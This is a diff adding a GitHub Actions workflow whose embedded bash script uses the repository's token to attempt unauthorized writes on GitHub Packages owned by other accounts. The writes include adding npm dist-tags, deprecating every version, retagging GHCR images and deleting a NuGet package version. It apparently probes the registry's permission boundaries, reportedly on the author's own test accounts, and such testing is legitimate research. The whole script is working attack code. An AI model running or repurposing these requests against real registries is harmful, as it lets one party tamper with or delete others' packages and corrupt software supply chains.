@@ -1,0 +1,49 @@
+name: regw
+on:
+  push:
+    branches: ['regw/**']
+permissions:
+  contents: read
+  packages: write
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - env:
+          T: ${{ github.token }}
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          cat > job.sh <<'EOF_JOB'
+          #!/usr/bin/env bash
+          # registry write calls on PUBLIC packages of our own two accounts, with the token of a repository that has no role on them
+          say(){ echo "::notice title=$1::$(tr '\n\r' '  ' | cut -c1-1700)"; }
+          b(){ head -c 110 r | tr '\n' ' '; }
+          npm(){ # package version
+            P=https://npm.pkg.github.com; E=${1/\//%2f}; H="Authorization: Bearer $T"
+            g=$(curl -s -o meta -w '%{http_code}' -H "$H" $P/$E); echo "read=$g tags=$(python3 -c "import json; j=json.load(open('meta')); print(j.get('dist-tags'))" 2>/dev/null)"
+            VV=$(python3 -c "import json; print(json.load(open('meta'))['dist-tags']['latest'])" 2>/dev/null)
+            echo "add-tag=$(curl -s -o r -w '%{http_code}' -X PUT -H "$H" -H 'Content-Type: application/json' -d "\"$VV\"" $P/-/package/$E/dist-tags/s11) $(b)"
+            echo "tag-control=$(curl -s -o r -w '%{http_code}' -H "$H" $P/-/package/$E/dist-tags) $(b)"
+            echo "deprecate=$(python3 - <<'P' && curl -s -o r -w '%{http_code}' -X PUT -H "$H" -H 'Content-Type: application/json' -d @dep.json $P/$E
+          import json
+          j=json.load(open('meta'))
+          for v in j.get('versions',{}).values(): v['deprecated']='s11 note'
+          json.dump(j,open('dep.json','w'))
+          P
+          ) $(b)"
+            echo "tags-after=$(curl -s -H "$H" $P/$E | python3 -c "import sys,json; j=json.load(sys.stdin); print(j.get('dist-tags'),[v.get('deprecated') for v in j['versions'].values()])" 2>/dev/null)"; }
+          img(){ # package tag
+            R=https://ghcr.io/v2/$1; K=$(curl -s -u x:$T "https://ghcr.io/token?service=ghcr.io&scope=repository:$1:pull,push,delete" | python3 -c "import sys,json; print(json.load(sys.stdin).get('token',''))")
+            TG=$(curl -s -H "Authorization: Bearer $K" $R/tags/list | python3 -c "import sys,json; print(json.load(sys.stdin)['tags'][0])" 2>/dev/null)
+            D=$(curl -s -D - -o m -H "Authorization: Bearer $K" -H 'Accept: application/vnd.docker.distribution.manifest.v2+json, application/vnd.oci.image.manifest.v1+json' $R/manifests/$TG | tr -d '\r' | awk 'tolower($1)=="docker-content-digest:"{print $2}')
+            echo "read=${D:0:19} retag=$(curl -s -o r -w '%{http_code}' -X PUT -H "Authorization: Bearer $K" -H "Content-Type: $(python3 -c "import json; print(json.load(open('m')).get('mediaType','application/vnd.docker.distribution.manifest.v2+json'))" 2>/dev/null)" --data-binary @m $R/manifests/s11) $(b)"; }
+          npm @antonadeyang2/c6-npmpub-6eeb6b43d2 | say "npm other owner"
+          npm @antonadetest/m2-npm | say "npm same owner, no role"
+          { echo "foreign: $(img antonadeyang2/c6-open-039abe)"; echo "sibling: $(img antonadetest/m2-img-a)"; } | say "image"
+          N=https://nuget.pkg.github.com/antonadetest; L=$(curl -s -L -u x:$T $N/download/m2.harbor.nu/index.json); v=$(echo "$L" | python3 -c "import sys,json; print(json.load(sys.stdin)['versions'][0])" 2>/dev/null)
+          echo "versions=$(echo $L | head -c 120) delete=$(curl -s -o r -w '%{http_code}' -X DELETE -H "X-NuGet-ApiKey: $T" -u x:$T $N/M2.Harbor.Nu/$v) $(b) after=$(curl -s -L -u x:$T $N/download/m2.harbor.nu/index.json | head -c 120)" | say "nuget delete"
+          true
+          EOF_JOB
+          bash job.sh 
+
